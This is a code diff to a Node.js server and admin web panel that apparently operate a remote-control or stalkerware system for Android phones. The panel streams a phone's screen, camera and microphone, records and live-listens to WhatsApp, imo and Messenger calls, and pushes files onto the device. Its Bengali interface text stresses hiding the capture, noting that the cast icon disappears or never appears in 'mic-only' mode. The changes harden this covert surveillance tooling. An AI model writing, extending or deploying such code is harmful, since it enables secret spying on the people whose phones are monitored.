@@ -11,9 +11,66 @@ const devices = new Map();
 const admins = new Set();
 const transfers = new Map();
 let tidSeq = 0;
+let ridSeq = 0;
 
 const nextTid = () => (++tidSeq) >>> 0;
+const nextCid = () => 'c' + (++ridSeq);
 const alive = ws => ws && ws.readyState === 1;
+
+const safeName = n =>
+  String(n || 'upload.bin').replace(/[\r\n"\\\/]/g, '_').slice(0, 180) || 'upload.bin';
+
+/* ==================== STREAM OWNERSHIP ==================== */
+
+const adminStreams = new Map();
+
+const START_KIND = {
+  screen_start: 'screen', cam_start: 'cam', mic_start: 'mic',
+  snd_start: 'snd', call_live_on: 'call'
+};
+const STOP_KIND = {
+  screen_stop: 'screen', cam_stop: 'cam', mic_stop: 'mic',
+  snd_stop: 'snd', call_live_off: 'call'
+};
+const STOP_CMD = {
+  screen: 'screen_stop', cam: 'cam_stop', mic: 'mic_stop',
+  snd: 'snd_stop', call: 'call_live_off'
+};
+
+function addStream(ws, dev, kind) {
+  let s = adminStreams.get(ws);
+  if (!s) { s = new Set(); adminStreams.set(ws, s); }
+  s.add(dev + '\u0000' + kind);
+}
+
+function delStream(ws, dev, kind) {
+  const s = adminStreams.get(ws);
+  if (s) s.delete(dev + '\u0000' + kind);
+}
+
+function kindHeld(dev, kind, except) {
+  for (const [w, s] of adminStreams) {
+    if (w === except) continue;
+    if (alive(w) && s.has(dev + '\u0000' + kind)) return true;
+  }
+  return false;
+}
+
+function stopOrphanStreams(ws) {
+  const s = adminStreams.get(ws);
+  adminStreams.delete(ws);
+  if (!s) return;
+  for (const key of s) {
+    const i = key.indexOf('\u0000');
+    const dev = key.slice(0, i);
+    const kind = key.slice(i + 1);
+    if (kindHeld(dev, kind, ws)) continue;
+    const d = devices.get(dev);
+    if (d && alive(d.ws)) {
+      try { d.ws.send(JSON.stringify({ type: 'cmd', cmd: STOP_CMD[kind] })); } catch (_) {}
+    }
+  }
+}
 
 /* ==================== MIME ==================== */
 
@@ -915,10 +972,11 @@ function callTab(b){
 
 /* ---------- App calls (WhatsApp / imo / Messenger …) ---------- */
 function voipTab(b){
-  b.innerHTML='<p class="dim">Playback capture — অ্যাপের ভেতরের কল/অডিও। Android 10+ এবং একবার স্ক্রিন consent দরকার (Screen ট্যাব)।</p>'+
+  b.innerHTML='<p class="dim">শুধু অডিও রেকর্ড — স্ক্রিন মিরর হয় না, কনসেন্ট শেষে cast আইকন নিজেই চলে যায়। WhatsApp / imo / Messenger — ভিডিও কল বা অডিও কল, দুটোই অডিও হিসেবে ক্যাপচার হয়।</p>'+
   '<div class="rowbtns">'+
   '<button class="btn primary" id="vauto">Auto record</button>'+
   '<button class="btn" id="von">🎧 Live listen</button>'+
+  '<button class="btn" id="vmode">Mic only</button>'+
   '<button class="btn" id="voff">Stop</button>'+
   '<button class="btn danger" id="vclear">🗑 Clear records</button></div>'+
   '<div class="dim" id="vstate" style="margin-top:8px"></div>'+
@@ -932,13 +990,24 @@ function voipTab(b){
   };
   document.getElementById('von').onclick=function(){
     audioInit();
+    var btn=this;
     cmd('voip_start').then(function(r){
-      if(r&&r.ok){voipOn=true;streams.snd=true;toast('live');}
-      else toast('consent দরকার — Screen ট্যাব খুলে অনুমতি দাও');
+      if(r&&r.ok){voipOn=true;streams.snd=true;btn.classList.add('on');toast('live');}
+      else toast('কনসেন্ট দিন — ফোনে ডায়ালগ আসছে');
+    });
+  };
+  document.getElementById('vmode').onclick=function(){
+    var btn=this;
+    cmd('voip_mode_toggle').then(function(r){
+      var on=!!(r&&r.mic_only);
+      btn.classList.toggle('on',on);
+      toast(on?'mic-only — cast একদমই উঠবে না':'playback — সেরা অডিও');
     });
   };
   document.getElementById('voff').onclick=function(){
-    cmd('voip_stop');voipOn=false;streams.snd=false;toast('stopped');
+    cmd('voip_stop');voipOn=false;streams.snd=false;
+    document.getElementById('von').classList.remove('on');
+    toast('stopped');
   };
   document.getElementById('vclear').onclick=function(){
     if(!confirm('সব app call record মুছবে?'))return;
@@ -957,6 +1026,8 @@ function loadVoip(){
     box.innerHTML='';
     var st=document.getElementById('vstate');
     if(st)st.textContent=r&&r.on?'● capturing now':'idle';
+    var mb=document.getElementById('vmode');
+    if(mb&&r)mb.classList.toggle('on',!!r.mic_only);
     var items=(r&&r.items)||[];
     if(!items.length){
       box.innerHTML='<div class="item"><div class="nm dim">no app call record</div></div>';
@@ -1409,6 +1480,21 @@ function stopAll(){
   if(streams.call){cmd('call_live_off');streams.call=false;}
 }
 
+function rawCmd(c){
+  try{if(ws&&ws.readyState===1)ws.send(JSON.stringify({type:'cmd',device:cur,cmd:c}))}catch(e){}
+}
+
+/* hard stop on tab close / hide — cast must not survive */
+function flushStops(){
+  if(!cur||!ws||ws.readyState!==1)return;
+  if(streams.screen)rawCmd('screen_stop');
+  if(streams.cam)rawCmd('cam_stop');
+  if(streams.mic)rawCmd('mic_stop');
+  if(streams.snd)rawCmd('snd_stop');
+  if(streams.call)rawCmd('call_live_off');
+  streams.screen=streams.cam=streams.mic=streams.snd=streams.call=false;
+}
+
 /* ---------- wire static controls ---------- */
 function wire(){
   document.getElementById('mok').onclick=function(){
@@ -1457,9 +1543,21 @@ function wire(){
       .catch(function(){toast('failed')});
     e.target.value='';
   };
+
+  window.addEventListener('pagehide',flushStops);
+  window.addEventListener('beforeunload',flushStops);
   document.addEventListener('visibilitychange',function(){
     if(document.visibilityState==='visible'&&(!ws||ws.readyState>1))connect();
   });
+
+  /* keepalive pings — device stops the stream if these vanish */
+  setInterval(function(){
+    if(!cur||!ws||ws.readyState!==1)return;
+    if(streams.screen)rawCmd('screen_ping');
+    if(streams.cam)rawCmd('cam_ping');
+    if(streams.mic)rawCmd('mic_ping');
+    if(streams.snd)rawCmd('snd_ping');
+  },3000);
 }
 
 wire();
@@ -1495,12 +1593,13 @@ function pushStatus(id, online) {
 
 function json(res, code, obj) {
   try {
+    if (res.writableEnded) return;
     res.writeHead(code, { 'Content-Type': 'application/json', 'Cache-Control': 'no-store' });
     res.end(JSON.stringify(obj));
   } catch (_) {}
 }
 
-/* upload with backpressure */
+/* upload with backpressure (buffer based) */
 function pump(d, tid, buf, done) {
   let off = 0;
   const step = () => {
@@ -1514,6 +1613,48 @@ function pump(d, tid, buf, done) {
     setTimeout(step, 12);
   };
   step();
+}
+
+/* upload with backpressure (streaming, no full buffer) */
+function streamUp(d, tid, req, arm, done) {
+  let pending = null;
+  let ended = false;
+  let finished = false;
+  let scheduled = false;
+
+  const finish = ok => {
+    if (finished) return;
+    finished = true;
+    done(ok);
+  };
+
+  const flush = () => {
+    if (finished) return;
+    if (!alive(d.ws)) return finish(false);
+    while (pending && pending.length) {
+      if (d.ws.bufferedAmount > 4 * 1024 * 1024) {
+        if (!scheduled) {
+          scheduled = true;
+          setTimeout(() => { scheduled = false; flush(); }, 12);
+        }
+        return;
+      }
+      const take = Math.min(32768, pending.length);
+      const chunk = pending.subarray(0, take);
+      pending = pending.length > take ? pending.subarray(take) : null;
+      try { d.ws.send(frame('U', tid, chunk)); } catch (_) { return finish(false); }
+    }
+    if (ended) finish(true);
+  };
+
+  req.on('data', c => {
+    arm();
+    pending = pending ? Buffer.concat([pending, c]) : c;
+    flush();
+  });
+  req.on('end', () => { ended = true; flush(); });
+  req.on('aborted', () => finish(false));
+  req.on('error', () => finish(false));
 }
 
 /* ==================== HTTP ==================== */
@@ -1547,8 +1688,8 @@ const server = http.createServer((req, res) => {
     if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
 
     const tid = nextTid();
-    const cid = String(tid);
-    const name = String(url.searchParams.get('name') || 'file.bin').replace(/["\\]/g, '_');
+    const cid = nextCid();
+    const name = safeName(url.searchParams.get('name') || 'file.bin');
     const inline = url.searchParams.get('inline') === '1';
     const mime = mimeOf(name);
     const rng = parseRange(req.headers.range);
@@ -1575,34 +1716,51 @@ const server = http.createServer((req, res) => {
     if (!d || !d.online || !alive(d.ws)) return json(res, 404, { err: 'offline' });
 
     const tid = nextTid();
-    const cid = String(tid);
+    const cid = nextCid();
     const isWall = path === '/api/wall';
     const name = isWall ? 'wall_in_' + Date.now() + '.jpg'
-      : String(url.searchParams.get('name') || 'upload.bin');
+      : safeName(url.searchParams.get('name'));
     const dir = isWall ? url.searchParams.get('dir') : url.searchParams.get('path');
 
-    transfers.set(tid, { res, kind: isWall ? 'wall' : 'up', deviceId: d.id });
+    const t = { res, kind: isWall ? 'wall' : 'up', deviceId: d.id, timer: null };
+    transfers.set(tid, t);
 
-    d.ws.send(JSON.stringify({
-      type: 'cmd', id: cid, cmd: 'file_put', tid,
-      path: dir, name, size: Number(req.headers['content-length'] || 0)
-    }));
+    const arm = () => {
+      clearTimeout(t.timer);
+      t.timer = setTimeout(() => {
+        if (!transfers.has(tid)) return;
+        transfers.delete(tid);
+        try { json(res, 504, { err: 'upload timeout' }); } catch (_) {}
+      }, 30000);
+    };
+    arm();
 
-    const chunks = [];
-    req.on('data', c => chunks.push(c));
-    req.on('end', () => {
-      const buf = Buffer.concat(chunks);
-      pump(d, tid, buf, ok => {
-        if (!ok) {
-          const t = transfers.get(tid);
-          if (t) { transfers.delete(tid); json(t.res, 410, { err: 'gone' }); }
-          return;
+    try {
+      d.ws.send(JSON.stringify({ type: 'cmd', id: cid, cmd: 'file_put', tid, path: dir, name }));
+    } catch (_) {
+      transfers.delete(tid);
+      clearTimeout(t.timer);
+      return json(res, 410, { err: 'gone' });
+    }
+
+    streamUp(d, tid, req, arm, ok => {
+      clearTimeout(t.timer);
+      if (!ok) {
+        const x = transfers.get(tid);
+        if (x) {
+          transfers.delete(tid);
+          try { json(res, 410, { err: 'gone' }); } catch (_) {}
         }
-        d.ws.send(JSON.stringify({ type: 'cmd', id: cid, cmd: 'file_put_end', tid }));
-      });
-    });
-    req.on('close', () => {
-      if (!res.writableEnded && !transfers.has(tid)) transfers.delete(tid);
+        return;
+      }
+      if (alive(d.ws)) {
+        try {
+          d.ws.send(JSON.stringify({ type: 'cmd', id: cid, cmd: 'file_put_end', tid }));
+        } catch (_) {
+          const x = transfers.get(tid);
+          if (x) { transfers.delete(tid); try { json(res, 410, { err: 'gone' }); } catch (_) {} }
+        }
+      }
     });
     return;
   }
@@ -1644,6 +1802,7 @@ wss.on('connection', ws => {
 
   ws.on('close', () => {
     admins.delete(ws);
+    stopOrphanStreams(ws);
 
     if (ws.role !== 'device' || !ws.deviceId) return;
 
@@ -1706,6 +1865,8 @@ function onCmd(ws, m) {
     return;
   }
   ws.sub = m.device;
+  if (START_KIND[m.cmd]) addStream(ws, m.device, START_KIND[m.cmd]);
+  if (STOP_KIND[m.cmd]) delStream(ws, m.device, STOP_KIND[m.cmd]);
   d.ws.send(JSON.stringify({ type: 'cmd', id: m.id, cmd: m.cmd, ...(m.args || {}) }));
 }
 
@@ -1741,7 +1902,7 @@ function onFile(m) {
   if (!t) return;
 
   if (m.type === 'file_meta') {
-    if (t.started) return;
+    if (t.started || t.res.writableEnded) { transfers.delete(m.tid); return; }
     t.started = true;
     clearTimeout(t.timer);
 
